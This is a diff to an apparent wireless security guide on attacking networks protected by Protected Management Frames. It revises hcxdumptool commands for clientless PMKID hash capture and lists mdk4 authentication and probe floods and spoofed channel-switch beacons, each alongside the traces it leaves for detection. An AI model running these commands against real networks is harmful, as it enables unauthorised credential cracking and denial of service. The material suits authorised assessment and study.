@@ -26,7 +26,7 @@ WPA3-SAE (AKM 8/9) mandates PMF. 6 GHz (Wi-Fi 6E/7) mandates WPA3 + PMF + often 
 
 | Avenue | Why it still works under PMF | Tooling | Observable |
 |---|---|---|---|
-| **PMKID clientless capture** | Capturing M1 needs no mgmt-frame spoof at all | `hcxdumptool --rds=1` → `hcxpcapngtool` | association-less probe from unknown radio (quiet) |
+| **PMKID clientless capture** | Capturing M1 needs no mgmt-frame spoof at all | `hcxdumptool --disable_disassociation --bpf=scope.bpf` → `hcxpcapngtool` | association-less probe from unknown radio (quiet) |
 | **Authentication DoS** (`mdk4 a`) | Auth frames are *pre-association* → not PMF-protected | `mdk4 wlan0mon a -a <AP>` | auth-frame flood, loud WIDS event |
 | **Association/probe floods** | Pre-association mgmt not covered by 802.11w | `mdk4 p` / custom scapy | probe/assoc storm |
 | **CSA (Channel Switch Announcement) beacon** abuse | Beacon CSA honoured by permissive clients unless beacon protection on | spoofed CSA beacon (scapy/mdk4) | anomalous CSA beacon; client follows to bogus channel |
@@ -43,7 +43,9 @@ The cleanest "bypass" of PMF and of the whole legality problem is to **not trans
 
 ```bash
 # clientless PMKID — PMF-safe, needs no client, no deauth
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --rds=1
+# hcxdumptool 6.3+/7.x: plain interface, BPF scope, and no disassociation frames
+hcxdumptool --bpfc="wlan addr1 aabbccddeeff or wlan addr2 aabbccddeeff or wlan addr3 aabbccddeeff or type mgt subtype probereq" > scope.bpf
+sudo hcxdumptool -i wlan0 -c 6a --rds=1 --disable_disassociation --bpf=scope.bpf -w dump.pcapng
 hcxpcapngtool -o hash.22000 dump.pcapng
 ```
 
